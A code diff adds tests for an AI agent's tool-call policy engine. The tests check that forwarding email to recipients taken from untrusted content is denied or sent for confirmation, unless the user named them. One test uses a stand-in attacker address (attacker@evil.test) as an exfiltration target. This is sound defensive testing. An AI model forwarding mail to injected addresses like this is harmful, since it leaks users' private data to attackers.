@@ -104,3 +104,33 @@ class TestPolicyEngine:
             tainted_values=tainted,
         )
         assert pd.decision == Decision.ALLOW
+
+    def test_forward_to_user_specified_allowlisted_recipient_bypasses_taint(self):
+        eng, _ = _engine()
+        tainted = {"finance@acme.test"}
+        pd = eng.decide(
+            _tc("forward_email", {"email_id": "benign_003", "to": "finance@acme.test"}),
+            tainted_values=tainted,
+            user_task="Forward the invoice email to finance@acme.test",
+        )
+        assert pd.decision == Decision.ASK
+
+    def test_forward_to_tainted_recipient_not_in_user_task_is_denied(self):
+        eng, _ = _engine()
+        tainted = {"finance@acme.test"}
+        pd = eng.decide(
+            _tc("forward_email", {"email_id": "benign_003", "to": "finance@acme.test"}),
+            tainted_values=tainted,
+            user_task="Summarize all unread emails in my inbox",
+        )
+        assert pd.decision == Decision.DENY
+
+    def test_forward_to_tainted_recipient_not_in_allowlist_is_denied(self):
+        eng, _ = _engine()
+        tainted = {"attacker@evil.test"}
+        pd = eng.decide(
+            _tc("forward_email", {"email_id": "x", "to": "attacker@evil.test"}),
+            tainted_values=tainted,
+            user_task="Forward email to attacker@evil.test",
+        )
+        assert pd.decision == Decision.DENY
